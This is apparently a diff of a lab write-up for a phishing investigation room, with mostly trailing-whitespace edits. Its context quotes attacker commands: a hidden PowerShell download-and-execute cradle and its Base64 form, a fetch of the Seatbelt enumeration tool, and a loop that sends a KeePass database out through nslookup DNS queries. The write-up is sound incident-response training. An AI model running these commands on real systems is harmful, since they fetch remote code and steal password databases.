@@ -30,7 +30,7 @@ In this first room of the Boogeyman series, we investigate an initial access and
 
 **Answer**: `agriffin@bpakcaging.xyz`
 
-**Why?**
+**Why?**  
 Opening `dump.eml` in Thunderbird shows the `From` header set to `Arthur Griffin <agriffin@bpakcaging.xyz>` (notice the typosquatted domain `bpakcaging.xyz` instead of `bpackaging.xyz`).
 
 ![](../../assets/Pasted%20image%2020261115170959.png)
@@ -40,7 +40,7 @@ Opening `dump.eml` in Thunderbird shows the `From` header set to `Arthur Griffin
 
 **Answer**: `julianne.westcott@hotmail.com`
 
-**Why?**
+**Why?**  
 From the same Thunderbird header view, the `To` recipient is `Julianne Westcott <julianne.westcott@hotmail.com>`.
 
 ![](../../assets/Pasted%20image%2020261115171000.png)
@@ -50,7 +50,7 @@ From the same Thunderbird header view, the `To` recipient is `Julianne Westcott 
 
 **Answer**: `ElasticMail.com`
 
-**Why?**
+**Why?**  
 Pasting the raw email headers into MXToolbox Header Analyzer and inspecting the `DKIM-Signature` record (`v=1; a=rsa-sha256; d=elasticemail.com; s=api;`) reveals the third-party mail relay service `ElasticMail.com` (`elasticemail.com`).
 
 ![](../../assets/Pasted%20image%2020261115171329.png)
@@ -62,7 +62,7 @@ Pasting the raw email headers into MXToolbox Header Analyzer and inspecting the 
 
 **Answer**: `Invoice_20230103.lnk`
 
-**Why?**
+**Why?**  
 Opening the attached `Invoice.zip` archive reveals a password-protected Windows shortcut file named `Invoice_20230103.lnk`.
 
 ![](../../assets/Pasted%20image%2020261115172142.png)
@@ -72,7 +72,7 @@ Opening the attached `Invoice.zip` archive reveals a password-protected Windows 
 
 **Answer**: `Invoice2023!`
 
-**Why?**
+**Why?**  
 Reading the body of the phishing email sent to Julianne shows the line: `You may use this code to view the encrypted file: Invoice2023!`.
 
 ![](../../assets/Pasted%20image%2020261115172253.png)
@@ -82,7 +82,7 @@ Reading the body of the phishing email sent to Julianne shows the line: `You may
 
 **Answer**: `aQBlAHgAIAAoAG4AZQB3AC0AbwBiAGoAZQBjAHQAIABuAGUAdAAuAHcAZQBiAGMAbABpAGUAbgB0ACkALgBkAG8AdwBuAGwAbwBhAGQAcwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AZgBpAGwAZQBzAC4AYgBwAGEAawBjAGEAZwBpAG4AZwAuAHgAeQB6AC8AdQBwAGQAYQB0AGUAJwApAA==`
 
-**Why?**
+**Why?**  
 After extracting `Invoice_20230103.lnk` and running `lnkparse Invoice_20230103.lnk`, the `DATA` section shows `powershell.exe` invoked with `-nop -windowstyle hidden -enc` followed by the Base64 payload above.
 
 ![](../../assets/Pasted%20image%2020261115172407.png)
@@ -92,7 +92,7 @@ After extracting `Invoice_20230103.lnk` and running `lnkparse Invoice_20230103.l
 
 **Answer**: `cdn.bpakcaging.xyz,files.bpakcaging.xyz`
 
-**Why?**
+**Why?**  
 Decoding the Base64 string from `lnkparse` in CyberChef gives `iex (new-object net.webclient).downloadstring('http://files.bpakcaging.xyz/update')`, which gives us the first domain (`files.bpakcaging.xyz`).
 
 ![](../../assets/Pasted%20image%2020261115172439.png)
@@ -113,7 +113,7 @@ This reveals the C2 loop connecting to `$s='cdn.bpakcaging.xyz:8080'`, giving us
 
 **Answer**: `Seatbelt`
 
-**Why?**
+**Why?**  
 In the `ScriptBlockText` output, we see the attacker downloading `Invoke-Seatbelt.ps1` as well as `iwr http://files.bpakcaging.xyz/sb.exe -outfile sb.exe` and executing `.\sb.exe -group=all` and `Seatbelt.exe -group=user`. Looking up `sb.exe` confirms it is a shortened name for the C# host enumeration tool `Seatbelt`.
 
 ![](../../assets/Pasted%20image%2020261115172925.png)
@@ -125,7 +125,7 @@ In the `ScriptBlockText` output, we see the attacker downloading `Invoke-Seatbel
 
 **Answer**: `Microsoft Sticky Notes`
 
-**Why?**
+**Why?**  
 Looking at the PowerShell logs, the attacker lists `AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\` and runs:
 
 ```powershell
@@ -143,7 +143,7 @@ The folder path confirms that `plum.sqlite` belongs to `Microsoft Sticky Notes`.
 
 **Answer**: `KeePass`
 
-**Why?**
+**Why?**  
 The `.kdbx` extension is an encrypted password database format used by `KeePass`.
 
 ![](../../assets/Pasted%20image%2020261115173136.png)
@@ -153,7 +153,7 @@ The `.kdbx` extension is an encrypted password database format used by `KeePass`
 
 **Answer**: `nslookup`
 
-**Why?**
+**Why?**  
 In `powershell.json`, the attacker reads the bytes of `C:\Users\j.westcott\Documents\protected_data.kdbx`, converts them to hex (`ToString X2`), splits the hex string into 50-character chunks, and exfiltrates each chunk via `nslookup`:
 
 ```powershell
@@ -167,7 +167,7 @@ $split = $hex -split '(\S{50})'; ForEach ($line in $split) { nslookup -q=A "$lin
 
 **Answer**: `Python` (or `SimpleHTTP`)
 
-**Why?**
+**Why?**  
 Opening `capture.pcapng` in Wireshark, filtering for `http contains "files.bpakcaging.xyz"`, and following the HTTP stream for `GET /update HTTP/1.1` reveals the response header `Server: SimpleHTTP/0.6 Python/3.10.7`.
 
 ![](../../assets/Pasted%20image%2020261115173816.png)
@@ -181,7 +181,7 @@ Opening `capture.pcapng` in Wireshark, filtering for `http contains "files.bpakc
 
 **Answer**: `POST`
 
-**Why?**
+**Why?**  
 Inspecting the C2 traffic to `159.89.205.40` (`cdn.bpakcaging.xyz:8080`) in Wireshark shows command output being sent back via `POST /27fe2489 HTTP/1.1`.
 
 ![](../../assets/Pasted%20image%2020261115173930.png)
@@ -191,7 +191,7 @@ Inspecting the C2 traffic to `159.89.205.40` (`cdn.bpakcaging.xyz:8080`) in Wire
 
 **Answer**: `DNS`
 
-**Why?**
+**Why?**  
 Because the attacker used `nslookup -q=A "$line.bpakcaging.xyz"` to send each 50-character hex chunk as a subdomain query, the exfiltration occurred over `DNS`.
 
 ## Task 3.4
@@ -199,7 +199,7 @@ Because the attacker used `nslookup -q=A "$line.bpakcaging.xyz"` to send each 50
 
 **Answer**: `%p9*31lL^Mz47E2GaT^y`
 
-**Why?**
+**Why?**  
 To find the output of the `sq3.exe ... plum.sqlite "SELECT * from NOTE limit 100"` command in `capture.pcapng`, we filter Wireshark for `http contains "sq3.exe"` and follow the corresponding TCP stream (`tcp.stream eq 750`).
 
 ![](../../assets/Pasted%20image%2020261115174625.png)
@@ -219,7 +219,7 @@ Decoding the decimal values in CyberChef using `From Decimal` reveals the conten
 ## Task 3.5
 **Extracting the Exfiltrated DNS Hex Chunks**
 
-**Why?**
+**Why?**  
 After manual inspection in Wireshark, I used `tshark` to filter for all DNS queries containing `.bpakcaging.xyz`:
 
 ```bash
